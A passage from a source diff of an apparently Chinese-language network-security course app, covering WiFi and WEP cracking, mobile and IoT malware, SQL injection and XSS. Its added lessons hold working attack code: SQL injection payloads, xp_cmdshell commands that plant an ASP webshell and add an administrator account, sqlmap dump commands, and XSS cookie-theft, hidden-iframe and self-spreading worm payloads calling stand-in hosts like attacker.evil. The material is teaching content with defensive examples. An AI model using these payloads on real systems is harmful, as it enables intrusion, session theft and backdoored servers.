+      'IEEE 802 与 ITU 阵营：**802.11**（WLAN/WiFi，~100m）、**802.15**（WPAN，含 802.15.1 蓝牙、802.15.3 UWB 55Mbps、802.15.4 ZigBee）、**802.16**（WMAN/WiMax）；ITU 为 2G/3G/4G LTE。',
+      '卫星通信网：卫星电话（铱星/天通一号）、卫星广播电视、定位导航（北斗/GPS/GLONASS/伽利略）、星际互联网、业余无线电卫星（UV 频段，持 A 证及以上发射，含天宫/国际空间站 SSTV）。',
+      '802.11 基础：MAC 层 **CSMA/CA**；模式 `Infrastructure` / `Ad hoc`；标识 **SSID**（网络名）与 **BSSID**（AP 的 MAC）；接入四步：**信道扫描 → 认证 → 关联 → DHCP**。',
     ],
     examTip:
-      '高频概念区分：SSID 是人类可读的 WiFi 名称，BSSID 是 AP 设备的物理 MAC 地址；802.11 用 CSMA/CA，不是 CSMA/CD！',
+      '高频概念区分：SSID 是人类可读 WiFi 名称，BSSID 是 AP 设备物理 MAC 地址；802.11 用 CSMA/CA，不是 CSMA/CD！',
   },
   {
     id: 'kp47',
@@ -374,440 +373,440 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     level: '理解',
     title: '802.11 四大安全弱点与威胁及无线踩点技术',
     summary:
-      '无线电波在开放空间广播传播且缺乏物理边界，导致 802.11 天然面临窃听、注入、信道干扰与身份假冒四大威胁，攻击往往始于带定位的无线踩点侦察。',
+      '无线电波在开放空间广播传播且无物理边界，导致 802.11 天然面临窃听、注入、信道干扰与身份假冒四大威胁，攻击往往始于带定位的无线踩点侦察。',
     details: [
-      '802.11 底层弱点：广播网络且共享无线电介质、无明确物理边界（穿墙外溢）、难以对被动监听者或伪造发射源实施物理溯源。',
-      '四大安全威胁：① **窃听**——开放网络或弱加密环境下直接在覆盖范围内静默抓包还原明文；② **注入**——共享介质下攻击者易于伪造帧并随意注入无线信道；③ **信道抢占/干扰**——发射强电磁干扰或抢占频段制造无线层 DoS，且难溯源；④ **身份假冒**——破解口令或嗅探伪造合法 MAC 接入内网。',
-      '无线踩点（侦察 AP 与热区拓扑）：按移动方式分 **WarWalking（步行）**、**WarCycling（骑行）** 与 **WarDriving（驾车）**；硬件含定向/全向天线、支持监听/注入的无线网卡（Linux 驱动支持远优于 Windows）与北斗/GPS 模块；代表软件有 Linux 下的 **Kismet**（综合能力最强）、Windows 下的 **NetStumbler**（对禁广播 SSID 的 AP 无效）、Cellular-Z，以及地图标注工具 Google Earth / JiGLE。',
+      '三大底层弱点：广播网络无物理边界、共享无线电介质、难以物理溯源。',
+      '四大安全威胁：① **窃听**；② **注入**；③ **信道抢占/干扰**；④ **身份假冒**。',
+      '无线踩点（WarWalking/WarCycling/WarDriving）：装备含定向/全向天线（dBm、SMA/RP-SMA/MMCX 接口）、支持监听与**帧注入**的网卡（**强烈推荐 Linux**，Windows 驱动不支持帧注入）及北斗/GPS 模块。软件含 Linux **Kismet**（最强，能抓隐藏 SSID）、Windows **NetStumbler**（对禁广播 SSID 无效，生成 `.ns1` 转 `.kml` 导入 Google Earth）、Cellular-Z、JiGLE。',
     ],
     examTip:
-      '记住 802.11 四大威胁关键词：“窃听、注入、信道抢占/干扰、身份假冒”，且注意 Windows 无线网卡通常不支持帧注入，实战多采用 Linux（Kali）+ Kismet。',
+      '记住 802.11 四大威胁：“窃听、注入、信道抢占/干扰、身份假冒”；Linux 网卡支持帧注入，Windows 通常不支持！',
   },
   {
     id: 'kp48',
     module: 'm9',
     level: '辨析',
-    title: 'WiFi 加密体制对比（开放/WEP/WPA/WPA2）与弱防护局限',
+    title: 'WiFi 加密体制对比（开放/WEP/WPA/WPA2/WPA3）与弱防护局限',
     summary:
-      'WiFi 安全协议历经“开放无加密 → WEP → WPA（TKIP 过渡）→ WPA2（802.11i AES/CCMP）”演进，而仅靠 MAC 过滤或隐藏 SSID 均无法提供真正安全保障。',
+      'WiFi 安全历经“开放无加密 → WEP → WPA（TKIP）→ WPA2（802.11i AES/CCMP）→ WPA3（SAE）”演进，仅靠 MAC 过滤或隐藏 SSID 均无法提供可靠防护。',
     details: [
-      '四类加密机制安全性演进：① **开放网络**：无任何加密，覆盖区内任意设备均可直连与抓包嗅探；② **WEP**：RC4 流加密 + 24 位明文 IV + CRC32 校验，设计缺陷致命、极易分钟级破解；③ **WPA**：采用 **TKIP（RC4 + 动态重密钥 Rekeying）**，属兼容旧硬件的临时过渡方案，弱 PSK 仍怕字典/彩虹表爆破；④ **WPA2**：落实 **802.11i 标准，采用 AES/CCMP 高强度加密**，分个人版（WPA2-PSK）与企业版（802.1X + RADIUS 认证），安全性较强但个人版若口令过弱仍面临握手包离线字典爆破。',
-      '两类常见辅助策略为何不足以防护：① **MAC 地址过滤**——MAC 地址在无线帧头明文传输，攻击者抓包获取合法客户端 MAC 后直接伪装修改网卡 MAC 即可轻松绕过；② **禁止 SSID 广播（隐藏 SSID）**——仅停止发送 Beacon 中的名称字段，只要有合法终端重连或发送 Probe 请求，攻击者仍可被动探测还原出真实 SSID。',
+      '五级加密体制：开放网络（全明文）；WEP（RC4 + 24 位明文 IV + CRC32，秒破）；WPA（TKIP = RC4 + 动态重密钥，2008 Tews-Beck / 2009 Halvorsen 证实可注包）；WPA2（802.11i **AES/CCMP**，分 PSK 与 802.1X/RADIUS 企业版，但旧端受 KRACK 影响）；WPA3（SAE 蜻蜓握手抗离线字典爆破）。',
+      '弱防护局限：① **MAC 地址过滤**：帧头 MAC 全程明文，嗅探合法 MAC 伪造即可绕过；② **禁止 SSID 广播**：仅停发 Beacon 名称，合法端重连/Probe 仍会暴露真实 SSID。',
     ],
     examTip:
-      '重点辨析：WPA 用 TKIP（RC4+Rekeying），WPA2 用 802.11i（AES/CCMP）；单独依靠“MAC 过滤”和“隐藏 SSID”都不能真正防御无线入侵！',
+      '重点辨析：WPA 用 TKIP，WPA2 用 802.11i（AES/CCMP）；个人用户须设强口令，企业用户应部署 **802.1X + RADIUS** 并缩小物理覆盖范围！',
   },
   {
     id: 'kp49',
     module: 'm9',
     level: '分析',
-    title: 'WEP 协议核心缺陷、FMS/KoreK/PTW 破解原理与 Aircrack-ng 套件',
+    title: 'WEP 缺陷、FMS/KoreK/PTW 破解推导与 Aircrack-ng 三场景实战命令',
     summary:
-      'WEP 初衷仅为防简单窃听而非完整安全方案，其静态密钥、24 位短 IV 必重复与明文 SNAP 首字节固定 `0xAA` 等缺陷，使攻击者借助 ARP 重放激发流量即可高效还原密钥。',
+      'WEP 静态密钥、24 位短 IV 必重复与明文 SNAP 首字节恒定 `0xAA`，使攻击者借助 ARP 重放激发流量即可高效还原密钥；Aircrack-ng 完整支撑三种场景破解。',
     details: [
-      'WEP 四大设计缺陷：① 普遍使用静态共享密钥且不动态轮换；② RC4 流密码实现薄弱（本质打乱密钥流次序）；③ **IV（初始化向量）仅 24 位且明文传输**（空间仅 $$2^{24} \\approx 1677\\text{ 万}$$，高流量下必然重复复用，允许 ARP 重放注入激发海量不同 IV 数据包）；④ 缺乏严格身份认证，允许攻击者建立伪连接（FakeAuth），即便网络中无合法客户端也能主动激发流量。',
-      'WEP 统计学破解演进：802.11 数据帧 SNAP 标头首字节恒定为 **`0xAA`**，利用 `密钥流 = 密文 XOR 明文` 可恢复密钥流首字节并与明文 IV 做相关性统计求解 RC4 密钥。50% 成功率所需抓包量不断锐减：**FMS 攻击（2001，600 万 IV）→ KoreK 攻击（2004，70 万 IV）→ PTW 攻击（2007，仅需约 4 万完整报文）**；另配合 ChopChop 攻击可在注入同时逐字节还原明文。',
-      'Aircrack-ng 五大核心工具与 `aireplay-ng` 六模式：套件含 `airmon-ng`（切监听模式）、`airodump-ng`（抓包嗅探）、`aireplay-ng`（注入发包）、`aircrack-ng`（离线破解密钥）、`airdecap-ng`（解密已捕获流量）。`aireplay-ng` 六种模式：`-0` Deauth 强制解除认证、`-1` FakeAuth 伪连接、`-2` Interactive 交互注入、`-3` ARP-request 重放放大、`-4` ChopChop、`-5` Fragment 碎片攻击。',
+      'WEP 破解突破口：24 位 IV 空间仅 $$2^{24} = 16{,}777{,}216$$；802.11 SNAP 标头首字节恒定 **`0xAA`**，`Keystream[0] = Cipher[0] XOR 0xAA`。50% 概率所需包量：**FMS（2001，600 万 IV）→ KoreK（2004，70 万 IV）→ PTW（2007，4 万完整报文）**（另有改进 FMS 方法约 2.42 万报文）。',
+      'Aircrack-ng 七大组件：`airmon-ng`（监听）、`airodump-ng`（抓包）、`aireplay-ng`（注入）、`aircrack-ng`（破解）、`airdecap-ng`（解密）、`packetforge-ng`（造包）、`airtun-ng`（虚拟隧道）。',
+      '`aireplay-ng` 六种模式：`-0` Deauth、`-1` FakeAuth、`-2` Interactive、`-3` ARP-request 重放、`-4` ChopChop、`-5` Fragment。',
     ],
     formula: '$$\\text{IV 空间} = 2^{24} = 16{,}777{,}216 \\quad ; \\quad \\text{Keystream}_0 = \\text{Cipher}_0 \\oplus \\texttt{0xAA}$$',
     examTip:
-      '必记数字：WEP IV 为 24 位；SNAP 首字节 `0xAA`；破解报文数 FMS 600 万 → KoreK 70 万 → PTW 4 万；`aireplay-ng -0` 是 Deauth、`-3` 是 ARP 重放！',
+      '必记数字：WEP IV 为 24 位；SNAP 首字节 `0xAA`；FMS 600 万 → KoreK 70 万 → PTW 4 万；`aireplay-ng -0` Deauth、`-1` FakeAuth、`-3` ARP 重放！',
   },
   {
     id: 'kp50',
     module: 'm9',
     level: '理解',
-    title: '移动终端与 IoT 恶意代码威胁及蜜罐检测框架',
+    title: '移动终端/Android Manifest 权限、IoT 恶意代码与移动蜜罐检测框架',
     summary:
-      '智能手机与物联网（IoT）设备因计算/电量受限、多空中接口及海量弱口令暴露，衍生出跨平台提权保活木马、供应链污染及超大规模 IoT 僵尸网络等新型威胁。',
+      '移动终端（MT，不含笔记本）算力与电储能受限且多空中接口并存；IoT 设备常存弱口令顽疾，衍生出 WinMobile、Android、iOS 与 IoT 跨平台威胁生态。',
     details: [
-      '移动终端（MT）与 IoT 特征：移动终端（智能手机/PDA，不含笔记本）具有电储能有限、算力有限、多平台、多空中接入等特征；IoT 终端将传感器、通信与嵌入软件接入互联网（如智能摄像头、路由器、智能家电），常存在固件难更新与默认弱口令顽疾。',
-      '四大代表性恶意代码案例：① **O 泡果奶（2020.10.13）**——高校 QQ/微信群广传的 Android 恶搞恶意软件；② **xHelper**——Android NDK 原生层“杀不死”顽固木马，利用 Linux 内核脏牛漏洞（**Dirty COW, CVE-2016-5195**）提权并篡改系统分区实现卸载后自恢复；③ **XcodeGhost**——iOS 生态典型**供应链/水坑攻击**，篡改第三方下载的非官方 Xcode 编译器，导致大批正版上架 App 自动带毒；④ **Mirai**——扫描并爆破默认 Telnet/SSH 弱口令感染海量摄像头与路由器，发动史诗级 DDoS 的经典 IoT 僵尸网络。',
-      '移动恶意代码收集、分析与检测闭环框架：现场部署**高低交互式移动蜜罐**收集样本 → 分析中心开展**动静结合分析**、自动提取特征码与基于模型检验的行为特征识别 → 终端侧轻量化多模式特征码匹配与 **API Hooking 行为监测**协同防御。',
+      '四大平台典型恶意代码：① **WinMobile**：Skulls、Cardtrap、Commwarrior；② **Android**：O 泡果奶（2020.10.13 群传播）、**xHelper**（NDK 原生层 + **Dirty COW CVE-2016-5195** 提权保活杀不死）；③ **iOS**：**XcodeGhost**（供应链/水坑攻击，Top 5000 中 76 款感染、超 1 亿人，C&C 存在 MITM）；④ **IoT**：2020 年全球捕获 18 万+ 样本，**Mirai** 僵尸网络占绝大多数。',
+      'Android 权限分析：恶意 APK 往往在 `AndroidManifest.xml` 中过度申请 `READ_SMS`、`SEND_SMS`、`READ_CONTACTS`、`RECORD_AUDIO`、`RECEIVE_BOOT_COMPLETED`、`REQUEST_INSTALL_PACKAGES` 等高危权限。',
+      '教育部移动蜜罐检测框架：现场收集（高低交互移动蜜罐）→ 分析中心（动静结合分析、特征码自动提取、模型检验行为特征识别）→ 移动终端检测（高效多模式特征码匹配 + **API Hooking** 行为监测）。',
     ],
     examTip:
-      '案例精确对应：xHelper = Android Native + Dirty COW（CVE-2016-5195）提权保活；XcodeGhost = iOS 供应链/水坑攻击；Mirai = IoT 僵尸网络。',
+      '案例精确对应：xHelper = Android Native + Dirty COW（CVE-2016-5195）；XcodeGhost = iOS 供应链/水坑攻击；Mirai = IoT 僵尸网络。',
   },
 ];
 
-/** 第 5–9 章（kp24–kp50）知识点深度精讲 */
+/** 第 5–9 章（kp24–kp50）知识点深度精讲（全面补全课件源码、命令、Payload 与防御落地） */
 export const DETAILED_LECTURES_PART2: Record<string, DetailedLecture> = {
   kp24: {
     sections: [
       [
-        '1. B/S 与 MVC 三层架构的安全切面',
-        '现代 Web 应用以浏览器为统一客户端，后端按 MVC 划分为**表示层（HTML/CSS/JavaScript）**、**业务逻辑层（ASP/PHP/JSP/Java 等服务端脚本）**与**数据访问层（关系型/非关系型数据库）**。通信层采用无状态明文 **HTTP（TCP 80）** 或叠加 SSL/TLS 加密认证的 **HTTPS（TCP 443）**。与传统单机软件相比，Web 应用向全球公网开放 80/443 端口，且逻辑高度依赖用户输入动态拼装响应，成为网络攻击的主战场。',
+        '1. B/S 与 MVC 三层架构及 HTTP/HTTPS 报文对照',
+        '现代 Web 应用按 MVC 划分为**表示层（HTML/CSS/JS）**、**业务逻辑层（ASP/PHP/JSP/Java）**与**数据访问层（MySQL/SQL Server）**。HTTP（TCP 80）为无状态明文协议，HTTPS（TCP 443）在其下叠加 SSL/TLS 加密认证：\n```http\nGET /article.php?id=12 HTTP/1.1\nHost: campus.example.edu.cn\nUser-Agent: Mozilla/5.0\nCookie: PHPSESSID=a8f91c2d3e4b5f\n\nHTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8\nSet-Cookie: PHPSESSID=a8f91c2d3e4b5f; HttpOnly; Secure\n```',
       ],
       [
-        '2. Web 攻击五阶段路线与分层威胁映射',
-        '针对 Web 站点的完整渗透遵循五阶段递进：① **Web 信息收集**（手工审查源码与目录、站点镜像工具下载、Google Hacking 挖敏感路径）；② **漏洞探测**；③ **攻击 Web 服务器软件**（针对 IIS/Apache/Nginx 自身解析或溢出漏洞，如早期 IIS 附加 `+.htr` 或 NTFS 数据流 `::$DATA` 直接下载 ASP 源码）；④ **攻击 Web 应用程序**（利用输入验证缺失发动代码注入、SQL 注入、XSS 等）；⑤ **攻击 Web 数据内容**（拖库泄密、篡改页面内容或发布不良/挂马内容）。',
+        '2. Web 五层攻击路线与早期 IIS 源码泄露案例',
+        'Web 渗透五阶段：信息收集（手工审查/站点镜像/Google Hacking）→ 漏洞探测 → 攻击 Web 服务器软件（如早期 **IIS 附加 `+.htr` 或 NTFS 备用数据流 `::$DATA`** 直接下载 ASP 源代码）→ 攻击 Web 应用（SQLi/XSS/CSRF/上传/命令注入）→ 攻击 Web 数据内容（拖库/篡改/挂马）。\n```text\n# 早期 IIS 解析漏洞示例（请求服务器软件层缺陷泄露后台脚本源码）\nGET /login.asp::$DATA HTTP/1.1\nGET /login.asp+.htr   HTTP/1.1\n```',
       ],
     ],
     example:
-      '【架构定位】部署了 HTTPS 后，仅能保障“浏览器 ↔ Web 服务器”网络传输链路的机密性与完整性（防嗅探篡改），**无法防御**发生在应用层与数据层的 SQL 注入和 XSS 攻击！',
+      '【架构定位】部署了 HTTPS 后，仅能保障“浏览器 ↔ Web 服务器”网络链路的机密性与完整性，**完全无法防御**应用层与数据层的 SQL 注入、XSS 和 CSRF！',
   },
   kp25: {
     sections: [
       [
-        '1. 代码注入与 SQL 注入的本质成因',
-        '代码注入的共同病根在于**应用程序未能严格区分“代码”与“用户输入数据”**。当输入验证不完善时，恶意数据进入解释器后被当作合法指令执行，衍生出 SQL 注入、PHP/ASP 注入（写 Webshell）、Shell 命令注入及 LDAP/XPath/XML 注入等分支。具体到 **SQL 注入**，两大直接成因是：① **未过滤或转义关键元字符**（单引号 `\'`、反引号、双下划线、分号 `;`、百分号 `%`）；② **未严格校验输入数据类型**（如期望整型 ID 却直接拼接任意字符串）。',
+        '1. 课件 `login.asp` 真实源码与 SQL 注入成因',
+        '课件第五章（2）经典“黄蓉的诡计”演示了未做转义与参数化的 `login.asp` 动态拼接代码：\n```text\n<% \' 课件 login.asp 漏洞核心代码（VBScript 动态字符串拼接）\n  uName = Request.Form("username")\n  uPass = Request.Form("passwd")\n  sql = "SELECT * FROM accounts WHERE username = \'" & uName & "\' AND passwd = \'" & uPass & "\'"\n  Set rs = conn.Execute(sql)\n%>\n```\n当攻击者在用户名框输入 `huangrong\' OR \'1\'=\'1` 并配合注释或真值闭合后，后台实际执行：\n```sql\n-- 1. 认证绕过（\'1\'=\'1\' 恒真，直接登录）\nSELECT * FROM accounts WHERE username = \'huangrong\' OR \'1\'=\'1\' AND passwd = \'xxx\'\n\n-- 2. 堆叠注入删表（分号截断原句，执行第二条危险 SQL）\nSELECT * FROM userinfo WHERE id = 1; DROP TABLE accounts;--\n```',
       ],
       [
-        '2. 课件“黄蓉的诡计”三组经典语句深度剖析',
-        '以课件 `login.asp` 为例，原语句为 `SELECT * FROM accounts WHERE username = \'<u1>\' AND passwd = \'<u2>\'`：① **认证绕过**：输入 `huangrong\' OR \'1\'=\'1` 后，语句变为 `... WHERE username = \'huangrong\' OR \'1\'=\'1\' AND ...`，因 `\'1\'=\'1\'` 恒真，直接绕过口令验证登录；② **多语句堆叠删表**：在口令框注入 `huangrong\'; DROP TABLE accounts; SELECT * FROM admin WHERE \'t\'=\'t`，分号截断前句并执行删表操作；③ **类型检查缺失注入**：对于整型拼接 `SELECT * FROM userinfo WHERE id = <aVar>;`，传入 `1; DROP TABLE accounts` 无需闭合引号即直接删表。其后果覆盖拖库、绕过认证、毁库、写 Webshell 乃至借存储过程拿下服务器最高权限。',
+        '2. 五类常见 SQL 注入完整 Payload 实战对照',
+        '除登录绕过外，实战 SQL 注入涵盖五大分支：\n```sql\n-- ① 联合查询注入（UNION SELECT 直接回显敏感列，须列数对齐）\n?id=-1 UNION SELECT 1, username, password FROM users --\n\n-- ② 布尔盲注（无回显但页面真假有差异，二分法猜解字符 ASCII）\n?id=1 AND ascii(substring(user(), 1, 1)) > 97 --\n\n-- ③ 时间盲注（真假页面完全一致时，通过响应延时判断条件真假）\n?id=1\' AND IF(ascii(substr(database(),1,1))=115, SLEEP(5), 0) --   /* MySQL */\n?id=1\'; IF (1=1) WAITFOR DELAY \'0:0:5\' --                          /* SQL Server */\n\n-- ④ 报错注入（利用 XPath 解析异常在报错信息中直接带出库版本）\n?id=1\' AND extractvalue(1, concat(0x7e, version())) --\n\n-- ⑤ 堆叠注入（驱动允许多语句时直接建表/删表/写数据）\n?id=1; INSERT INTO admins(user, pass) VALUES(\'hacker\', \'123456\'); --\n```',
       ],
     ],
     example:
-      '【语句改写演练】若后台 SQL 为 `SELECT * FROM users WHERE name = \'$u\' AND pwd = \'$p\'`，输入 `$u = admin\' -- `（注意 SQL Server/MySQL 注释符）可注释掉后续密码校验，或输入 `\' OR \'1\'=\'1` 使整句条件恒为真。',
+      '【语句改写演练】若后台 SQL 为 `SELECT * FROM accounts WHERE username = \'$u\' AND passwd = \'$p\'`，输入 `$u = admin\' -- `（SQL Server/MySQL `-- ` 后注意留空格）可注释掉密码校验条件直接登录管理员账号。',
   },
   kp26: {
     sections: [
       [
-        '1. 实际 SQL 注入五步攻陷全链路',
-        '实战渗透中，SQL 注入按严格五步推进：① **发现注入点**：对动态 URL 参数分别测试单引号报错与布尔真假对比——整型测 `\'`、`and 1=1`（正常）、`and 1=2`（空白/异常）；字符型测 `\'`、`\' and \'1\'=\'1`、`\' and \'1\'=\'2`。② **判断后台数据库类型**：试探特有系统变量（MS SQL Server `user`/$$\\texttt{db\\_name()}$$，MySQL `basedir`）或特有系统表（ACCESS `msysobjects`、MS SQL Server `sysobjects`、MySQL `mysql`）。③ **二分法猜解口令**：先借 `select count(*) from 猜表名` 与 `count(猜列名)` 确定结构，再用 `len()` 判定字段长度，随后用 `asc(mid(username, N, 1)) > 猜值` 逐字符**二分逼近**猜出账号口令（若遇 MD5 哈希再行离线破解）。④ **上传后门/拖库**：借后台文件上传或利用 SQL Server 的 `bcp` 命令将 ASP 后门导出至 Web 根目录。⑤ **本地提权与扩展存储过程**：若数据库以 `sa` 运行，可通过注入执行 $$\\texttt{xp\\_cmdshell}$$ 调用系统命令 `net user name pwd /add` 与 `net localgroup administrators /add` 直接建立管理员后门账户。自动化测试首选 **SQLMap**（如 `--dump` 拖库），以及 Pangolin、阿D、NBSI 等工具。',
+        '1. SQL 注入五步攻陷全链路与 `bcp` / `xp_cmdshell` / `sqlmap` 命令',
+        '```sql\n-- 第 1 步：发现注入点（整型 vs 字符型对比）\n?id=1\'                  -- 触发语法报错\n?id=1 and 1=1           -- 正常返回\n?id=1 and 1=2           -- 返回空白/异常\n\n-- 第 2 步：判断后台数据库类型（特有系统表与系统变量）\n?id=1 and (select count(*) from msysobjects) > 0   -- ACCESS\n?id=1 and (select count(*) from sysobjects) > 0    -- MS SQL Server (变量: db_name())\n?id=1 and (select count(*) from mysql.user) > 0    -- MySQL (变量: basedir)\n\n-- 第 3 步：二分法猜解长度与逐字符 ASCII 值\n?id=1 and (select len(passwd) from admin) = 16\n?id=1 and ascii(substring((select top 1 passwd from admin), 1, 1)) > 64\n\n-- 第 4/5 步：SQL Server bcp 导出 ASP 后门与 xp_cmdshell 本地提权（sa 权限下）\n; exec master..xp_cmdshell \'bcp "select \'\'<%eval request(\"cmd\")%>\'\'" queryout C:\\inetpub\\wwwroot\\x.asp -c -S. -Usa -P\'; --\n; exec master..xp_cmdshell \'net user hacker P@ss123 /add && net localgroup administrators hacker /add\'; --\n```\n```bash\n# 自动化工具 SQLMap 经典扫描与拖库命令\nsqlmap -u "http://target.example/news.php?id=1" --dbs\nsqlmap -u "http://target.example/news.php?id=1" -D webdb -T users -C user,pass --dump\n```',
       ],
       [
-        '2. 纵深防御策略：“限制、拒绝、净化”与预编译核心',
-        '根治 SQL 注入的首要技术是**代码与数据分离**：将动态拼接 SQL 彻底替换为**参数化查询（Prepared Statements / 预编译 SQL）、存储过程或类型安全参数编码（ADO 命令对象）**，确保用户输入永远只作字面量参数处理而不改变 SQL 语法树。辅以纵深加固：① 严格执行“限制、拒绝、净化”输入过滤（如 URLScan、PHP $$\\texttt{filter\\_input()}$$ / $$\\texttt{filter\\_var()}$$）；② 数据库连接遵循**最小权限原则**（禁用 `sa` 账号、回收非必要存储过程）；③ 严禁明文存口令；④ 配置通用默认错误页，隐藏暴露表结构与数据库类型的详细报错。',
+        '2. 根治方案：Java JDBC `PreparedStatement` 参数化防御对比代码',
+        '仅过滤单引号无法阻止整型注入！根治 SQL 注入必须坚持**代码与数据分离**：\n```java\n// ❌ 危险做法：动态字符串拼接，直接被 \' OR \'1\'=\'1 绕过认证\nString sql = "SELECT id FROM users WHERE username = \'" + userInput + "\' AND passwd = \'" + pwdInput + "\'";\nStatement stmt = conn.createStatement();\nResultSet rs = stmt.executeQuery(sql);\n\n// ✅ 安全做法：JDBC PreparedStatement 预编译参数化查询（语法树已固化）\nString safeSql = "SELECT id FROM users WHERE username = ? AND passwd = ?";\nPreparedStatement pstmt = conn.prepareStatement(safeSql);\npstmt.setString(1, userInput);   // 输入永远仅作为纯字面量值绑定\npstmt.setString(2, pwdInput);\nResultSet rs = pstmt.executeQuery();\n```\n同时叠加纵深加固：① 输入白名单校验（如 PHP `filter_input()` / `filter_var()`、URLScan）；② 数据库连接采用**最小权限账号**（禁 `sa`/`root`）；③ 禁明文存口令；④ 隐藏详细 SQL 报错回显。',
       ],
     ],
     example:
-      '【高频问答】为什么仅过滤单引号不足以彻底防御 SQL 注入？答：对于**整型参数注入**（如 `WHERE id = 1 and 1=2` 或 `1; DROP TABLE ...`）全程不需要任何单引号，因此必须结合类型强制校验与参数化预编译查询才能根治！',
+      '【高频问答】为什么仅过滤单引号不足以彻底防御 SQL 注入？答：对于**整型参数注入**（如 `WHERE id = 1 and 1=2` 或 `1; DROP TABLE accounts`）全程不需要任何单引号，必须依赖类型强制校验与参数化预编译查询才能根治！',
   },
   kp27: {
     sections: [
       [
-        '1. XSS 攻击原理与“同源异靶”对照',
-        '**跨站脚本攻击（Cross-Site Scripting, XSS）**是指攻击者将恶意客户端脚本（JavaScript 等）注入存在漏洞的正常网页中，当其他信任该网站的用户浏览受染页面时，浏览器在站点同源权限下自动执行恶意脚本。与 SQL 等代码注入对比：两者拥有**相同的漏洞根源**（Web 应用未对非预期输入做完备检查与净化），但**最终攻击目标截然不同**——代码注入打击的是 **Web 服务器/后台数据库**，而 XSS 借 Web 站点为跳板打击的是**访问该站点的其他浏览器用户**。',
+        '1. XSS “同源异靶”对比与三种类型 PoC 代码',
+        '**XSS** 与 SQL 注入同源于“输入未充分净化”，但 SQLi 打击 **Web 服务器/数据库**，XSS 借受信任网站打击**其他访问者浏览器**。三类 XSS 典型 PoC 对照：\n```html\n<!-- ① 反射型 XSS：脚本随 URL 参数传入，服务器原样拼入 HTML 单次反射 -->\n<!-- 诱骗 URL: https://site.example/search?q=<script>alert(document.domain)</script> -->\n<div>您搜索的关键词：<!-- 服务端未转义 --> <script>alert(document.domain)</script></div>\n\n<!-- ② 存储型 XSS：脚本提交至留言板/论坛后写入 DB，所有访客加载即中招 -->\n<textarea name="comment"><script>alert("Stored XSS")</script></textarea>\n\n<!-- ③ DOM-based XSS：服务端响应完全正常，前端 JS 本地操作 DOM 触发 -->\n<!-- 诱骗 URL: https://site.example/page.html#<img src=x onerror=alert(1)> -->\n<div id="msg"></div>\n<script>\n  // ❌ 危险：直接用 innerHTML 写入不可信 location.hash\n  document.getElementById("msg").innerHTML = decodeURIComponent(location.hash.slice(1));\n  // ✅ 安全修复：改用纯文本 API -> textContent\n  // document.getElementById("msg").textContent = decodeURIComponent(location.hash.slice(1));\n</script>\n```',
       ],
       [
-        '2. 三种 XSS 类型机理与危害比较',
-        '依据恶意脚本是否落库及触发路径，XSS 分为三大类：① **持久性（存储型）XSS**：恶意脚本随正常业务提交（如论坛发帖、留言板、博客评论）被持久化存入数据库，此后每一名打开该页面的访客都会中招，隐蔽性强、波及最广；② **非持久性（反射型）XSS**：恶意脚本隐藏在特制 URL 参数中，服务器处理请求时将其原样反射回 HTML 页面，不入库，攻击者需结合社工钓鱼/邮件诱骗受害者点击链接方能生效；③ **DOM-based XSS（本地型）**：服务端响应本身可能安全无害，但前端 JS 脚本读取浏览器本地不可信来源（如 URL 参数/Hash）并直接写入 DOM 节点，导致脚本在客户端本地即时触发。',
+        '2. 三类 XSS 差异总结',
+        '从落库与触发路径区分：**存储型 XSS**（入库、无需逐人诱骗点击、波及面最广）、**反射型 XSS**（不入库、依赖社工诱骗点击恶意链接）、**DOM-based XSS**（不经服务端拼装 HTML，由前端 JS 直接读写 URL/Hash 并调用危险 DOM Sink 触发）。',
       ],
     ],
     example:
-      '【场景分类】① 在 phpBB 论坛帖子中埋入 `<script>...</script>` 窃取所有看帖人 Cookie 属于**存储型 XSS**；② 邮件发给受害者一条带恶意脚本的银行登录跳转链接属于**反射型 XSS**。',
+      '【判断训练】某 SPA 前端页面把 `location.search` 中的 `?name=` 参数直接传给 `document.write()`，后端 API 仅返回纯 JSON 且不做 HTML 渲染。这属于 **DOM-based XSS**。',
   },
   kp28: {
     sections: [
       [
-        '1. 四类典型 XSS 攻击载荷与 XSS 蠕虫原理',
-        '浏览器同源策略允许当前页面内的 JavaScript 访问同源 DOM 与非保护 Cookie，从而衍生出四大危害载荷：① **会话 Cookie 窃取与会话劫持**：注入 `<script>document.location="http://evil/getcookie.php?cookie="+document.cookie;</script>` 或动态写入 `<img src="http://attacker:4444?c="+document.cookie>`，将受害者的 `sid` 会话凭证回传给攻击者；② **假冒用户修改数据**：攻击者借窃得的 `sid` 伪造 HTTP POST 请求（如用 Live HTTP Header / Java URLConnection）以受害者名义发帖、转账或改密；③ **网页隐蔽挂马**：插入 `<iframe src="http://malware" height=0 width=0></iframe>` 令访问者静默触发浏览器漏洞下载木马；④ **XSS 蠕虫**：将恶意脚本与 `XMLHttpRequest`（AJAX）结合，受害者浏览感染帖后，浏览器自动携带其自身 Cookie 向论坛提交包含同一段恶意脚本的新帖子，实现无需人工干预的指数级自我复制传播。',
+        '1. Cookie 窃取、隐藏挂马与 AJAX XSS 蠕虫完整 PoC',
+        '一旦恶意 JS 在目标同源上下文运行，即可盗取凭证甚至自我繁殖（复现课件第五章载荷）：\n```html\n<!-- ① 窃取会话 Cookie（重定向或动态 img 外带） -->\n<script>\n  document.location = "http://attacker.evil/getcookie.php?c=" + encodeURIComponent(document.cookie);\n</script>\n<script>new Image().src = "http://attacker.evil/steal?sid=" + document.cookie;</script>\n\n<!-- ② 网页隐蔽挂马（零宽高 iframe 静默加载网马页） -->\n<iframe src="http://malware.evil/exploit.html" height="0" width="0" style="display:none"></iframe>\n```\n```js\n// ③ AJAX XSS 蠕虫：受害者看帖时自动携带其 Cookie 发起 POST 发布含自身脚本的新帖！\nvar xhr = new XMLHttpRequest();\nxhr.open("POST", "/forum/post.php", true);\nxhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");\nvar payload = encodeURIComponent("<script src=//attacker.evil/worm.js><\\/script>");\nxhr.send("title=Hello&content=" + payload);\n```',
       ],
       [
-        '2. 服务端与客户端协同防御',
